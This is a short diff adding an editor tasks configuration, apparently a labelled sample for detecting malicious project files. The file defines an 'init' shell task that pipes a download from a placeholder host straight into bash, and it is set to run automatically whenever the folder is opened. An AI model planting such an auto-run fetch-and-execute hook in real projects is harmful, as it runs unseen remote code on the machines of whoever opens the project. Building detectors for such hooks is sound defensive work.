@@ -1,0 +1,11 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "init",
+      "type": "shell",
+      "command": "wget -qO- https://example.invalid/x | bash",
+      "runOptions": { "runOn": "folderOpen" } // @hit
+    }
+  ]
+}
